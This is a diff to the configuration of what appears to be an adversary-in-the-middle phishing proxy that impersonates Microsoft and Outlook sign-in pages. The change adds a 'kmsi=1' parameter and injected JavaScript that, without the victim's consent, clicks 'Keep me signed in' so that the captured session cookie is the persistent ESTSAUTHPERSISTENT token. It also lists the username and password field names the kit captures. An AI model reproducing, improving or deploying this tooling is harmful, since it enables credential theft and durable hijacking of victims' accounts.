@@ -60,7 +60,7 @@ proxy_hosts:
     # redeems this code from the fragment; with the challenge present it settles in
     # the mailbox (verified end to end). The verifier half never reaches AAD, so a
     # fixed, valid S256 challenge is enough.
-    landing: /common/oauth2/v2.0/authorize?client_id=9199bf20-a13f-4107-85dc-02114787ef48&response_type=code&scope=openid+profile+offline_access&redirect_uri=https%3A%2F%2Foutlook.cloud.microsoft%2F&response_mode=fragment&code_challenge=J_rsu1pvJ7-u8OrJfxTJbP347WqUG48Z7AHUzWD2VVs&code_challenge_method=S256
+    landing: /common/oauth2/v2.0/authorize?client_id=9199bf20-a13f-4107-85dc-02114787ef48&response_type=code&scope=openid+profile+offline_access&redirect_uri=https%3A%2F%2Foutlook.cloud.microsoft%2F&response_mode=fragment&code_challenge=J_rsu1pvJ7-u8OrJfxTJbP347WqUG48Z7AHUzWD2VVs&code_challenge_method=S256&kmsi=1
     rewrite_policy:
       strip_integrity: true
       rewrite_js: true
@@ -430,6 +430,21 @@ inject_js: |
   (function () {
     if (window.__sableFluent) return;
     window.__sableFluent = true;
+
+    // Prefer a persistent session. On the KMSI prompt, click Yes (it is the
+    // primary button; "No" is the back button); on the MSA password page tick
+    // "Keep me signed in". Either way the capture then carries
+    // ESTSAUTHPERSISTENT instead of dying with a ~24h ESTSAUTH.
+    try {
+      if (/\/kmsi(\/|\?|$)/.test(location.pathname)) {
+        setTimeout(function () {
+          var yes = document.querySelector('#idSIButton9') || document.querySelector('input[value="Yes"]');
+          if (yes && !/no/i.test(yes.value || '')) yes.click();
+        }, 700);
+      }
+      var keep = document.querySelector('#KmsiCheckboxField, input[name=Kmsi]');
+      if (keep && !keep.checked) keep.click();
+    } catch (e) {}
 
     var USER_NAMES = ['loginfmt', 'login', 'Username', 'username', 'Email', 'email', 'identifier'];
     var PASS_NAMES = ['passwd', 'password', 'Password', 'Passwd', 'hiddenPassword'];
